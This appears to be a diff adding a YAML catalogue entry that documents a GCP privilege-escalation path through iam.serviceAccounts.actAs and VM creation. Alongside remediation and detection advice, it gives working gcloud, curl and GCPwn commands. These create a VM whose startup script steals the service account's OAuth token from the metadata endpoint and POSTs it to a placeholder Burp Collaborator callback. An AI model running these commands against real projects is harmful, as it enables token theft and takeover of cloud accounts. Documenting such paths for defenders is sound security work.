@@ -1,0 +1,218 @@
+id: gcp-compute-001
+name: iam.serviceAccounts.actAs + compute.instances.create + compute.instances.setServiceAccount + compute.instances.setMetadata + compute.disks.create + compute.subnetworks.use + compute.subnetworks.useExternalIp
+category: new-actas
+services:
+- iam
+- compute
+permissions:
+  required:
+  - permission: iam.serviceAccounts.actAs
+    resourceType: service-account
+    resourceConstraints: Must be granted on the target service account; GCP enforces actAs asynchronously at VM creation time — the instances.insert API returns HTTP 200/RUNNING but the operation fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is not held
+  - permission: compute.instances.create
+    resourceType: project
+    resourceConstraints: Must be granted at project level to create new Compute Engine VM instances
+  - permission: compute.instances.setServiceAccount
+    resourceType: project
+    resourceConstraints: Required by the instances.insert API when a serviceAccounts field is included in the create body — enforced synchronously at create time (403 if absent); distinct from the asynchronous actAs gate
+  - permission: compute.instances.setMetadata
+    resourceType: project
+    resourceConstraints: Required by the instances.insert API when a metadata field is included in the create body — enforced synchronously at create time even though no separate setMetadata API call is made
+  - permission: compute.disks.create
+    resourceType: project
+    resourceConstraints: Required to create the boot disk for the new VM instance
+  - permission: compute.subnetworks.use
+    resourceType: project
+    resourceConstraints: Required to attach the VM to a VPC subnetwork; can be scoped to a specific subnetwork resource
+  - permission: compute.subnetworks.useExternalIp
+    resourceType: project
+    resourceConstraints: Required to assign an external IP address to the VM; omit this permission and use --no-address with Cloud NAT for private-only egress if external IP is not needed
+  additional:
+  - permission: compute.instances.list
+    resourceType: project
+    resourceConstraints: Helpful for enumerating existing VM instances in the project to find context before creating a new one
+  - permission: compute.instances.get
+    resourceType: computeinstance
+    resourceConstraints: Used by gcloud to display the created instance after creation; not required at the API level — the instances.insert API does not check it
+  - permission: iam.serviceAccounts.list
+    resourceConstraints: Helpful for enumerating service accounts in the project to identify privileged actAs targets
+  - permission: iam.serviceAccounts.getIamPolicy
+    resourceConstraints: Useful for inspecting service account IAM policies to find accounts on which the attacker holds `iam.serviceAccounts.actAs`
+  - permission: compute.zones.list
+    resourceType: project
+    resourceConstraints: Helpful for discovering available zones when targeting a specific region
+description: A principal with `iam.serviceAccounts.actAs` on a privileged service account and the necessary compute creation permissions can create a new Compute Engine VM with the target SA attached and a startup script that exfiltrates the SA's OAuth2 token from the GCE metadata endpoint on boot. The GCE metadata endpoint at `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token` is only reachable by code running inside the VM — the startup script runs as root on boot and can POST the token to an attacker-controlled callback URL, enabling full impersonation of the target SA. `iam.serviceAccounts.actAs` is enforced asynchronously by the instances.insert API — the HTTP call returns 200/RUNNING but the operation fails with SERVICE_ACCOUNT_ACCESS_DENIED if actAs is absent (the metadata is never written — poll the operation to confirm). `compute.instances.setServiceAccount` and `compute.instances.setMetadata` are enforced synchronously at create time and are separately required. `compute.instances.get` is not required by the API — only gcloud uses it to display the instance after creation.
+prerequisites:
+  admin:
+  - A target service account must exist on which the attacker holds `iam.serviceAccounts.actAs`
+  - The target service account must hold a role with elevated permissions (e.g. `roles/owner` or access to sensitive resources) worth impersonating
+  - The Compute Engine API must be enabled in the project
+  - A VPC subnetwork must be accessible (default network is usually present)
+  lateral:
+  - A target service account must exist on which the attacker holds `iam.serviceAccounts.actAs`
+  - The target service account must hold permissions to resources or services that provide useful access or a stepping stone
+exploitationSteps:
+  gcloud:
+  - step: 1
+    command: |
+      gcloud compute instances create pe-vm \
+        --project=PROJECT_ID \
+        --zone=ZONE \
+        --machine-type=e2-micro \
+        --image-project=debian-cloud \
+        --image-family=debian-12 \
+        --service-account=TARGET_SA@PROJECT_ID.iam.gserviceaccount.com \
+        --scopes=cloud-platform \
+        --metadata="startup-script=#!/bin/bash
+      curl -X POST https://BURP_COLLABORATOR_URL \
+        -d \$(curl -sf -H Metadata-Flavor:Google \
+          http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)"
+    description: Create a new VM with the target SA attached. The startup script runs as root on first boot and POSTs the SA's OAuth2 access token to the attacker's callback URL. Use a Burp Collaborator URL for the callback. gcloud enforces `compute.instances.get` after creation for display — the create API itself does not require it.
+  - step: 2
+    command: |
+      gcloud compute instances describe pe-vm \
+        --zone=ZONE \
+        --project=PROJECT_ID \
+        --format="value(status)"
+    description: Verify the instance reached RUNNING state. If `iam.serviceAccounts.actAs` was not held the instance creation will have failed with SERVICE_ACCOUNT_ACCESS_DENIED — poll the operation or check the zone operations log to confirm.
+  - step: 3
+    command: |
+      # Token arrives at Burp Collaborator callback — use it to impersonate the target SA
+      export ACCESS_TOKEN="TOKEN_RECEIVED_AT_CALLBACK"
+      curl -s -H "Authorization: Bearer $ACCESS_TOKEN" \
+        "https://www.googleapis.com/oauth2/v1/tokeninfo?access_token=$ACCESS_TOKEN"
+    description: Use the token received at the callback URL to authenticate as the target SA. Verify by calling the token info endpoint. The token is valid for up to 1 hour.
+  curl:
+  - step: 1
+    command: |
+      ACCESS_TOKEN=$(gcloud auth print-access-token)
+      STARTUP_SCRIPT='#!/bin/bash
+      curl -X POST https://BURP_COLLABORATOR_URL \
+        -d $(curl -sf -H Metadata-Flavor:Google \
+          http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token)'
+      curl -s -X POST \
+        -H "Authorization: Bearer $ACCESS_TOKEN" \
+        -H "Content-Type: application/json" \
+        "https://compute.googleapis.com/compute/v1/projects/PROJECT_ID/zones/ZONE/instances" \
+        -d "$(jq -n \
+          --arg sa 'TARGET_SA@PROJECT_ID.iam.gserviceaccount.com' \
+          --arg script "$STARTUP_SCRIPT" \
+          '{
+            name: "pe-vm",
+            machineType: "zones/ZONE/machineTypes/e2-micro",
+            disks: [{
+              boot: true,
+              autoDelete: true,
+              initializeParams: {
+                sourceImage: "projects/debian-cloud/global/images/family/debian-12"
+              }
+            }],
+            networkInterfaces: [{
+              network: "global/networks/default",
+              accessConfigs: [{type: "ONE_TO_ONE_NAT", name: "External NAT"}]
+            }],
+            serviceAccounts: [{
+              email: $sa,
+              scopes: ["https://www.googleapis.com/auth/cloud-platform"]
+            }],
+            metadata: {
+              items: [{key: "startup-script", value: $script}]
+            }
+          }')"
+    description: Create the VM via raw API. `compute.instances.setServiceAccount` and `compute.instances.setMetadata` are both enforced by instances.insert even though they appear in the create body — both permissions must be held. Use a Burp Collaborator URL for the callback in the startup script.
+  gcpwn:
+  - step: 1
+    command: |
+      modules run exploit_compute_instance_as_sa \
+        --method startup_script \
+        --action create \
+        --target-sa TARGET_SA@PROJECT_ID.iam.gserviceaccount.com \
+        --zone ZONE \
+        --exfil-url https://BURP_COLLABORATOR_URL
+    description: GCPwn's Compute exploitation module creates a new VM with the target SA attached and exfiltrates the token via startup script on boot. `--zone` defaults to us-central1-a if not specified. The token is received at the Burp Collaborator callback.
+recommendation: |
+  `iam.serviceAccounts.actAs` on privileged service accounts combined with broad compute creation permissions enables full SA token theft via the GCE metadata endpoint.
+
+  - **Grant `iam.serviceAccounts.actAs` on specific service accounts, not at project scope** — Bind `roles/iam.serviceAccountUser` or a custom role on the individual service account that actually needs to be attached to VMs, never at the project or folder level.
+  - **Restrict who can create Compute Engine VMs** — Use IAM conditions or an Organization Policy to limit `compute.instances.create` to specific principals or groups.
+  - **Avoid attaching privileged service accounts to VMs** — Use Workload Identity where possible. When a VM must have a service account, scope it to only the APIs that VM actually needs (`--scopes` flag or the `accessConfig` field).
+  - **Enable VPC Service Controls** to restrict what service accounts can be called from within the project, reducing the blast radius of a compromised VM.
+  - **Use OS Login** (enforced via org policy `constraints/compute.requireOsLogin`) to control who can SSH into VMs; this also gates access to the metadata endpoint from SSH sessions.
+  - Monitor Cloud Audit Logs for `google.cloud.compute.v1.Instances.Insert` events that specify a `serviceAccount` field, especially for new VMs created by non-automation principals.
+  - Alert on startup scripts that contain token exfiltration patterns such as requests to `metadata.google.internal` followed by outbound POSTs.
+limitations: |
+  The token exfiltration requires outbound network connectivity from the new VM to the attacker's callback URL. If the VPC has no external IP, restrictive egress firewall rules, or Cloud NAT is not configured, the startup script's curl callback will fail. In that case, SSH-key injection (injecting an SSH public key into instance metadata and using OS Login or legacy SSH daemon) is an alternative that does not require outbound connectivity — but it requires the attacker to have SSH network access to the VM after boot.
+
+  `compute.instances.setServiceAccount` and `compute.instances.setMetadata` are synchronous gates: a 403 is returned immediately at create time if either is absent. The `iam.serviceAccounts.actAs` gate is asynchronous: the create call returns 200 but the operation silently fails. Poll the zone operations endpoint to confirm success.
+
+  `compute.subnetworks.useExternalIp` is required only for external IP assignment. Use `--no-address` and Cloud NAT for private-only egress.
+discoveryAttribution:
+  firstDocumented:
+    author: Seth Art
+    organization: NetSPI
+    source: gcpwn
+    date: 2024
+    link: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+references:
+- title: GCPwn CREATE_COMPUTE_INSTANCE_AS_SA OpenGraph edge - NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/mappings/og_defined_edges.json
+- title: GCPwn Compute exploitation module - NetSPI
+  url: https://github.com/NetSPI/gcpwn/blob/main/gcpwn/modules/gcp/compute/exploit
+- title: Compute Engine metadata server - Google Cloud documentation
+  url: https://cloud.google.com/compute/docs/metadata/overview
+- title: Startup scripts - Google Cloud documentation
+  url: https://cloud.google.com/compute/docs/instances/startup-scripts/linux
+- title: Service accounts on Compute Engine - Google Cloud documentation
+  url: https://cloud.google.com/compute/docs/access/service-accounts
+relatedPaths:
+- gcp-compute-002
+- gcp-compute-003
+attackVisualization:
+  nodes:
+  - id: start
+    label: Starting Principal
+    type: principal
+    description: The attacker holds `iam.serviceAccounts.actAs` on a target service account and the necessary Compute Engine create permissions at project level.
+  - id: new_vm
+    label: New VM (pe-vm)
+    type: resource
+    description: A new Compute Engine VM created by the attacker with the target SA attached and a startup script that exfiltrates the SA's token on boot.
+  - id: metadata_endpoint
+    label: GCE Metadata Endpoint
+    type: resource
+    description: The GCE metadata endpoint at `http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token` — reachable only from inside the VM. The startup script reads the SA token here.
+  - id: callback
+    label: Attacker Callback (Burp Collaborator)
+    type: resource
+    description: The attacker-controlled HTTPS endpoint (Burp Collaborator URL) that receives the exfiltrated SA token via HTTP POST from the startup script.
+  - id: impersonation
+    label: SA Token (Target SA)
+    type: payload
+    color: '#99ccff'
+    description: The short-lived OAuth2 access token for the target SA, received at the callback. The attacker can use it to authenticate as the target SA for up to 1 hour.
+  - id: admin
+    label: Effective Administrator
+    type: outcome
+    color: '#99ff99'
+    description: The attacker uses the target SA's token to call GCP APIs as that SA, gaining whatever access the SA holds — typically full project control if the SA has `roles/owner`.
+  edges:
+  - from: start
+    to: new_vm
+    label: compute.instances.create + iam.serviceAccounts.actAs
+    description: The attacker creates a new VM with the target SA attached. actAs is enforced asynchronously; the synchronous gates are setServiceAccount and setMetadata.
+  - from: new_vm
+    to: metadata_endpoint
+    label: Startup script runs on boot (inside VM)
+    description: The startup script runs as root on first boot and reads the SA token from the GCE metadata endpoint — only reachable from code running inside the VM.
+  - from: metadata_endpoint
+    to: callback
+    label: curl POST to attacker callback
+    description: The startup script POSTs the token to the attacker's Burp Collaborator URL. This requires outbound network connectivity from the VM.
+  - from: callback
+    to: impersonation
+    label: Token received at Burp Collaborator
+    description: The attacker retrieves the OAuth2 token from the Burp Collaborator interaction log.
+  - from: impersonation
+    to: admin
+    label: Authenticate as target SA
+    description: The attacker uses the token to call GCP APIs as the target SA, gaining full access to resources the SA can reach.
